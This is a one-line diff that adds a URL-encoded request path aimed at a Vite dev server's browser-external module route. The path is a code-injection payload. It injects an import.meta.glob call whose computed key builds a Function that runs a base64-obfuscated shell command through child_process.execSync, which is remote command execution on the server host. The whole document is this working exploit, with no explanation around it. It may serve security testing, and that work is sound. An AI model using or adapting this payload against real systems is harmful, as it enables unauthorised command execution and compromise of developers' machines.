@@ -1,0 +1,1 @@
+/@id/__vite-browser-external:%60);}});%0Aimport.meta.glob('./*',{[Function%60return%20globalThis.process.getBuiltinModule('child_process').execSync(Buffer.from('aWQ=','base64').toString()).toString()%60%60%60]:1});%0Avar%20z=new%20Proxy({},{get(_,key){throw%20new%20Error(%60?import
